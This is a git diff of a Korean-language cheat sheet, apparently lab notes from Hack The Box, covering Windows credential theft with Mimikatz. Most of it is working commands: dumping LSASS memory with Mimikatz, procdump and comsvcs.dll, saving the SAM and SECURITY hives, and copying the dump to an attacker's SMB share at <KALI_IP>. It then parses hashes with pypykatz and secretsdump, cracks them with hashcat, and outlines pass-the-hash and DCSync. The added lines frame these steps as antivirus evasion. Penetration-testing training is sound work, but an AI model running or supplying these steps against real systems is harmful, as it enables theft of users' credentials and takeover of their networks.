@@ -12,22 +12,21 @@ mimikatz는 Windows 자격증명 덤프의 사실상 표준 도구다. LSASS(Loc
 
 Windows 8.1/Server 2012 R2 이후부터 WDigest가 기본 비활성화되어 평문 패스워드 추출이 차단되었다. 그러나 레지스트리 수정으로 WDigest를 활성화한 뒤 피해자가 재로그인하면 이후 다시 평문 패스워드를 추출할 수 있다.
 
-AV/EDR에서 mimikatz.exe나 LSASS 메모리 접근을 탐지하는 경우가 많다. 메모리 로드, 이름 변경, LSASS 덤프 후 오프라인 파싱 등 다른 방법을 시도할 수 있지만 탐지나 차단을 피한다고 보장할 수 없다.
+AV/EDR에서 mimikatz.exe를 탐지하는 경우가 많으므로, 메모리 로드, 이름 변경, LSASS 덤프 후 오프라인 파싱 등의 우회 방법을 활용한다.
 
 ---
 
 ## 기본 설정
 
-`mimikatz.exe`는 Windows 기본 설치 파일이 아니다. 대상 Windows에 파일이 있을 때 관리자 권한 PowerShell을 열고, 파일이 있는 폴더에서 실행한다. 아래의 `privilege::debug` 같은 명령은 PowerShell이 아니라 실행 후 나타나는 `mimikatz #` 프롬프트에 입력한다. Mimikatz 파일이 없어도 아래의 **LSASS 메모리 덤프** 방법은 사용할 수 있다.
+Windows 관리자 PowerShell에서 `mimikatz.exe`가 있는 폴더로 이동해 실행한다. 아래 `privilege::debug`부터는 `mimikatz #` 프롬프트에 입력한다.
 
 ```powershell
-# 대상 Windows: 관리자 권한 PowerShell
-cd C:\Tools\mimikatz\x64   # 실제 mimikatz.exe가 있는 폴더로 변경
+cd C:\Tools\mimikatz\x64   # 예시 경로: 실제 파일 위치로 변경
 .\mimikatz.exe
 ```
 
-```text
-# mimikatz # 프롬프트에서 실행
+```bash
+# mimikatz # 프롬프트
 privilege::debug
 # -> Privilege '20' OK  (성공)
 # -> ERROR kuhl_m_privilege_simple ; RtlAdjustPrivilege (20) c0000061 (실패 -> 관리자 권한 부족)
@@ -54,10 +53,10 @@ sekurlsa::logonpasswords
 # - NTLM 해시 (msv 패키지)
 # - SHA1 해시
 # - 평문 패스워드 (WDigest 활성 시)
-# - Kerberos 관련 자격증명 (티켓 추출 명령은 아래 절 참고)
+# - Kerberos 티켓 (TGT, TGS)
 
 # 특정 패키지만 (속도 빠름)
-sekurlsa::msv          # MSV 자격증명 (NTLM 해시 등)
+sekurlsa::msv          # NTLM 해시만
 sekurlsa::wdigest      # WDigest 평문 패스워드
 sekurlsa::kerberos     # Kerberos 자격증명
 sekurlsa::tspkg        # TS 패키지
@@ -100,7 +99,8 @@ kerberos::list /export
 # 특정 LUID 세션의 티켓 (klist 결과에서 LUID 확인)
 sekurlsa::tickets /export /luid:0x1234
 
-# TGT 확인: 출력에서 Server Name이 krbtgt인 항목 확인
+# 기존 `sekurlsa::tickets | findstr /i "krbtgt"`는 Mimikatz 내부에서 실행할 수 없음
+# TGT 확인: 출력에서 krbtgt 항목 확인
 sekurlsa::tickets
 ```
 
@@ -153,111 +153,83 @@ lsadump::dcsync /domain:corp.local /all /csv
 
 ---
 
-## LSASS 메모리 덤프 (오프라인 파싱)
+## LSASS 메모리 덤프 (AV 우회 — 오프라인 파싱)
 
-LSASS 덤프는 실행 중인 `lsass.exe`의 메모리를 파일로 저장한 것이다. 대상 Windows에서 덤프를 만들고 Kali/Pwnbox로 옮긴 뒤 `pypykatz`로 분석한다. 이 과정에는 대상의 관리자 권한이 필요하며, 보안 설정이나 AV/EDR이 덤프 생성을 차단할 수 있다. 대상 Windows에 `mimikatz.exe`가 없어도 아래 방법을 사용할 수 있다.
-
-### 덤프 생성 — 대상 Windows
-
-작업 관리자를 관리자 권한으로 열고 **Local Security Authority Process** 또는 세부 정보 탭의 `lsass.exe`를 우클릭해 **덤프 파일 만들기**를 선택한다. 완료 창에 표시되는 경로가 실제 저장 위치다. HTB 실습에서는 `C:\Users\HTB-ST~1\AppData\Local\Temp\lsass.DMP`로 표시되었다. 이후 명령의 폴더 경로는 자신의 완료 창에 표시된 값으로 바꾼다.
-
-ProcDump가 있는 환경에서는 관리자 CMD에서 다음과 같이 생성할 수 있다. `-ma`는 전체 덤프, `-r`은 프로세스 복제본을 사용한 덤프다. 두 명령 중 하나를 실행한다.
+AV가 mimikatz.exe를 탐지하는 경우, LSASS 메모리를 덤프 파일로 저장한 뒤 다른 머신에서 파싱한다. 덤프 생성 자체도 탐지·차단될 수 있다.
 
 ```cmd
+:: Task Manager (GUI)
+:: 세부 정보 탭 -> lsass.exe 우클릭 -> 덤프 파일 만들기
+:: C:\Users\<user>\AppData\Local\Temp\lsass.DMP 생성
+:: 실습 예시: C:\Users\HTB-ST~1\AppData\Local\Temp\lsass.DMP
+
 :: procdump (Sysinternals)
 procdump.exe -ma lsass.exe lsass.dmp
+:: 복제본 덤프
 procdump.exe -ma -r lsass.exe lsass.dmp
 ```
 
-Windows 기본 파일인 `comsvcs.dll`을 이용할 수도 있다. 아래 PowerShell 명령은 LSASS의 실제 PID를 구한 뒤 덤프를 생성한다. `comsvcs.dll,` 뒤의 쉼표가 필요하다. 이 방식도 AV/EDR에 탐지될 수 있다.
-
 ```powershell
-# 대상 Windows: 관리자 PowerShell
+# comsvcs.dll (Windows 기본 내장, 관리자 PowerShell)
 New-Item -ItemType Directory -Force C:\Temp | Out-Null
 $lsassProcessId = (Get-Process lsass).Id
 rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $lsassProcessId C:\Temp\lsass.dmp full
 ```
 
-CMD에서는 PID를 확인해 `<PID>`를 실제 숫자로 바꿔 넣는다. GUI 없이 `taskmgr.exe`를 실행하는 명령이 아니라 `rundll32.exe`로 덤프를 만드는 방법이다.
-
 ```cmd
+:: GUI 없이 CMD에서 PID 확인 후 덤프 생성
 tasklist | findstr lsass
+mkdir C:\Temp
 rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <PID> C:\Temp\lsass.dmp full
-```
 
-기존 `createdump` 명령도 아래에 남긴다. 다만 `createdump.exe`는 모든 Windows의 `.NET Framework` 경로에 기본 제공되는 도구가 아니므로, 실제 파일과 지원 옵션이 확인된 환경에서만 사용한다.
-
-```cmd
-:: createdump (.NET Runtime 포함 환경)
+:: createdump (.NET Runtime 포함 환경, 실제 파일 존재 여부 확인)
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\createdump.exe -u -f lsass.dmp <PID>
 ```
 
-### SMB 공유로 전송 — Pwnbox와 대상 Windows
-
-먼저 Pwnbox에서 SMB 공유를 연다. `susshare`가 공유 이름이고 `$HOME/Documents`가 파일이 저장될 Pwnbox 폴더다. 이 터미널은 전송이 끝날 때까지 켜 둔다. `<KALI_IP>`는 현재 Pwnbox의 VPN 주소로 바꾼다.
+작업 관리자 덤프를 옮길 때는 다음처럼 Pwnbox에서 SMB 공유를 연 뒤, Windows CMD에서 **덤프 파일이 있는 폴더**로 이동한다. `cd`에 파일명 `lsass.DMP`까지 넣지 않는다. `<칼리IP>`는 현재 Pwnbox VPN IP다.
 
 ```bash
-# Pwnbox 터미널 1
-mkdir -p "$HOME/Documents"
+# Pwnbox: 이 터미널은 전송이 끝날 때까지 켜 둔다
 sudo python3 /usr/share/doc/python3-impacket/examples/smbserver.py -smb2support susshare "$HOME/Documents"
 ```
 
-작업 관리자로 덤프를 만들었다면 Windows CMD에서 **덤프 파일이 들어 있는 폴더**로 이동해 전송한다. `cd`에 `lsass.DMP`까지 넣으면 파일을 폴더처럼 열려고 하므로 실패한다. 아래는 HTB 실습에서 성공한 경로와 명령이다.
-
 ```cmd
-:: 대상 Windows CMD: 작업 관리자가 표시한 폴더로 변경
+:: 대상 Windows CMD: 작업 관리자가 표시한 폴더에서 실행
 cd /d "C:\Users\HTB-ST~1\AppData\Local\Temp"
-:: 이동 전 원본 해시 확인
-certutil -hashfile lsass.DMP SHA256
-move lsass.DMP "\\<KALI_IP>\susshare"
+move lsass.DMP "\\<칼리IP>\susshare"
 ```
 
-`move`는 다른 컴퓨터의 공유로 파일을 보낸 뒤 원본을 지운다. 원본을 남기려면 PowerShell의 `Copy-Item`을 사용한다. 두 명령 모두 같은 SMB 공유로 파일을 전송한다. 한 실습에서 `Copy-Item`이 네트워크 오류를 내고 `move`가 성공했지만, 환경도 초기화되어 두 명령의 차이가 원인이라고 확인된 것은 아니다.
+`move`는 전송 후 Windows 원본을 지운다. 원본을 남기는 `Copy-Item`도 같은 SMB 전송이다. 이번 실습에서 두 명령의 성공 여부가 달랐던 원인은 확인되지 않았다. 다른 전송 방법은 [Windows → Linux](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/file-transfer/windows-to-linux.md)에 정리한다.
 
 ```powershell
-# 대상 Windows: 원본을 남기는 전송 방법
-Copy-Item -LiteralPath 'C:\Users\HTB-ST~1\AppData\Local\Temp\lsass.DMP' -Destination '\\<KALI_IP>\susshare\lsass.DMP'
+# 대상 Windows PowerShell: 원본을 남기는 방법
+Copy-Item -LiteralPath 'C:\Users\HTB-ST~1\AppData\Local\Temp\lsass.DMP' -Destination '\\<칼리IP>\susshare\lsass.DMP'
 ```
 
-다른 공유 이름이나 HTTP 업로드 방법은 [Windows → Linux 파일 전송](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/file-transfer/windows-to-linux.md)에 정리한다.
-
-### 덤프 확인과 분석 — Pwnbox
-
-전송 중에 만들어진 파일은 아직 불완전할 수 있다. Windows 전송 명령이 끝난 뒤 파일 크기를 확인한다. 중요한 파일은 Windows 원본의 SHA-256과 Pwnbox의 `sha256sum` 값도 비교한다. `move`를 쓸 때는 원본이 지워지므로 Windows 해시를 **이동 전에** 확인해야 한다.
-
 ```bash
-# Pwnbox 터미널 2: 전송 완료 후 확인 및 파싱
+# Pwnbox: 전송한 파일명에 맞춰 실행
 cd "$HOME/Documents"
-ls -lh lsass.DMP
-sha256sum lsass.DMP
 pypykatz lsa minidump lsass.DMP
-pypykatz lsa minidump lsass.DMP --json   # JSON 출력
+pypykatz lsa minidump lsass.dmp
+pypykatz lsa minidump lsass.dmp --json   # JSON 출력
 ```
 
-`pypykatz` 출력의 `== MSV ==` 아래 `NT`는 평문 비밀번호가 아니라 32자리 16진수 NT 해시다. Vendor처럼 특정 계정의 `NT` 값을 확인한 뒤 Hashcat 모드 `1000`으로 크래킹한다. `lsass.DMP` 파일 자체를 Hashcat에 넣지 않는다. Hashcat 옵션과 워드리스트 사용법은 [Hashcat 치트시트](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/password-cracking/hashcat.md)를 참고한다.
+출력의 `MSV` → `NT`가 NT 해시다. 평문 비밀번호가 필요하면 이 값을 Hashcat 모드 `1000`으로 크래킹한다. 자세한 사용법은 [Hashcat](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/password-cracking/hashcat.md)을 참고한다.
 
 ```bash
-# Pwnbox: <NT_HASH>를 pypykatz가 출력한 실제 값으로 변경
 hashcat -m 1000 '<NT_HASH>' /usr/share/wordlists/rockyou.txt
-hashcat -m 1000 '<NT_HASH>' --show
 ```
 
----
-
-## SAM/SYSTEM/SECURITY 하이브 분석
-
-아래 레지스트리 하이브는 LSASS 메모리 덤프와 다른 파일이다. SAM/SYSTEM으로 로컬 계정 해시를, SECURITY를 추가해 LSA Secrets 등을 분석한다. 자세한 절차는 [SAM/SYSTEM 덤프](https://github.com/jaejun835/Cheat_Sheet/blob/main/windows/privilege-escalation/sam-system-dump.md)를 참고한다.
-
-```cmd
-:: 타겟 Windows 관리자 CMD에서 레지스트리 하이브 저장
+```bash
+:: impacket 파싱을 위한 레지스트리 하이브 저장 (타겟 Windows에서 실행)
 reg save HKLM\SYSTEM system.hive
 reg save HKLM\SAM sam.hive
 reg save HKLM\SECURITY security.hive
-:: 파일을 Kali로 전송 후
+:: -> 파일을 칼리로 전송 후
 ```
 
 ```bash
-# Kali에서 hive 파일 파싱
+# 칼리에서 hive 파일 파싱
 impacket-secretsdump -system system.hive -sam sam.hive -security security.hive LOCAL
 ```
 
@@ -331,18 +303,14 @@ Domain            : CORP
 ...
          * Username : john
          * Domain   : CORP
-         * NTLM     : <32자리 16진수 = 16바이트 NT 해시>
-         * SHA1     : <40자리 16진수 = 20바이트 SHA1 값>
+         * NTLM     : <32바이트 NTLM 해시>
+         * SHA1     : <40바이트 SHA1 해시>
          * Password : (null)            <- WDigest 비활성 시
          * Password : Password1!       <- WDigest 활성 시 평문
 ```
-
-Mimikatz의 `NTLM`과 Pypykatz의 `== MSV ==` 아래 `NT`는 같은 종류의 NT 해시다. 해시 자체는 비밀번호가 아니며, 평문이 출력되지 않았다면 [Hashcat 치트시트](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/password-cracking/hashcat.md)의 NTLM 모드 `1000`으로 크래킹을 시도한다.
 
 ---
 
 ## 흐름
 
 관리자 권한 셸 확보 → privilege::debug → sekurlsa::logonpasswords → 해시/티켓 추출 → PtH / PtT / DCSync → 권한 상승
-
-오프라인 분석: 대상 Windows에서 `lsass.DMP` 생성 → Pwnbox로 전송 → `pypykatz lsa minidump` → `MSV`의 `NT` 확인 → 필요하면 `hashcat -m 1000`으로 크래킹
